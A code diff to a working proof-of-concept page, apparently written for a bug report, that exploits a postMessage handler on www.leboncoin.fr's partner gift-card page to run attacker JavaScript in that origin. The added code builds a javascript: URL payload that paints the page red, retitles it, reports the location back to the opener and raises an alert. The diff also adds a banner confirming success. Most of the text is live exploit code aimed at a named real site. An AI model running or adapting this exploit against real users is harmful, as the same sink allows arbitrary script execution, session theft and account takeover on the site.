@@ -14,6 +14,7 @@
   .fail { color:#f85149; }
   .info { color:#8b949e; }
   .warn { color:#d29922; }
+  #banner { background:#238636; color:#fff; padding:.8rem 1rem; border-radius:6px; font-weight:bold; margin:.8rem 0; font-size:1.05rem; }
 </style>
 </head>
 <body>
@@ -27,6 +28,8 @@ via two independent <code>postMessage</code> sinks. No login, no user interactio
 <button id="btnF2">1. Fire F2 (partner-page postMessage → javascript: in www)</button>
 <button id="btnF11" class="secondary">2. Fire F11 (GAM safeframe listener → javascript: in www)</button>
 <button id="btnBoth" class="secondary">3. Fire both</button>
+
+<div id="banner" hidden></div>
 
 <div id="log">Ready. Click a button. If Chrome blocks the popup, allow popups for this origin and retry.</div>
 
@@ -43,15 +46,22 @@ const sleep = ms => new Promise(r => setTimeout(r, ms));
 
 // ---- F2: partner-page handler assigns location.href with no origin/scheme check ----
 const F2_URL = 'https://www.leboncoin.fr/partners/gift-card-apple';
-// the payload confirms back to this opener via postMessage (this page is cross-origin
-// from www, so it can never read the popup's DOM itself)
-const F2_PAYLOAD = "javascript:void(window.opener&&window.opener.postMessage('LBC_F2_PWNED','*'),document.title='LBC_F2_PWNED',document.documentElement.setAttribute('data-lbc-f2','poc'))";
+// The payload paints the popup page red, retitles it, confirms back to this opener via
+// postMessage (this page is cross-origin from www, so it can never read the popup's DOM
+// itself), then raises the classic alert() last — some tabs suppress dialogs without user
+// activation, so the red screen and the green banner are the same proof if no alert shows.
+const F2_PAYLOAD = `javascript:(function(){var g=document.createElement('div');g.textContent='XSS EXECUTED on '+(location.host||'www.leboncoin.fr');g.style.cssText='position:fixed;inset:0;z-index:2147483647;background:#b00020;color:#fff;display:flex;align-items:center;justify-content:center;font:700 34px/1.3 system-ui,sans-serif;text-align:center;padding:2rem;box-sizing:border-box';(document.body||document.documentElement).appendChild(g);document.title='LBC_F2_PWNED';document.documentElement.setAttribute('data-lbc-f2','poc');try{window.opener&&window.opener.postMessage({lbc:'LBC_F2_PWNED',host:location.host,href:location.href},'*')}catch(e){};setTimeout(function(){try{alert('XSS on '+location.host)}catch(e){}},150)})()`;
 
 let f2Confirmed = false;
 window.addEventListener('message', e => {
-  if (e.data === 'LBC_F2_PWNED') {
+  const d = e.data;
+  if (d === 'LBC_F2_PWNED' || (d && d.lbc === 'LBC_F2_PWNED')) {
     f2Confirmed = true;
-    log('F2: CONFIRMED — javascript: executed inside the www.leboncoin.fr origin and posted back. title+data-lbc-f2 set on www.', 'ok');
+    const where = e.origin || (d && d.href) || 'https://www.leboncoin.fr';
+    log('F2: CONFIRMED — javascript: executed inside ' + where + '. The popup page is now red with "XSS EXECUTED" (and an alert, where the browser allows it).', 'ok');
+    const b = document.getElementById('banner');
+    b.hidden = false;
+    b.textContent = 'F2 CONFIRMED — attacker JavaScript ran in ' + where;
   }
 });
 
@@ -59,14 +69,15 @@ async function fireF2() {
   f2Confirmed = false;
   log('F2: opening ' + F2_URL);
   const w = window.open(F2_URL);
-  if (!w) { log('F2: popup blocked — allow popups and retry', 'fail'); return false; }
+  if (!w) { log('F2: popup blocked — allow popups for this site and retry', 'fail'); return false; }
+  try { w.focus(); } catch (e) {}
   // listener registers late; re-post every 700ms for a few seconds (matches the report)
   for (let i = 0; i < 12 && !f2Confirmed; i++) {
     await sleep(700);
     try { w.postMessage({ redirect: F2_PAYLOAD }, '*'); } catch (e) { log('F2: postMessage error ' + e, 'fail'); }
   }
   if (f2Confirmed) return true;
-  log('F2: no confirmation. Either the partner page has not finished loading, or DataDome served its challenge page instead of the app (no listener registered). Close the popup, wait, and retry.', 'warn');
+  log('F2: no confirmation yet. The popup may still be loading, or DataDome served its challenge instead of the partner page (no listener registered). If the popup tab title became LBC_F2_PWNED, it did fire.', 'warn');
   return false;
 }
 
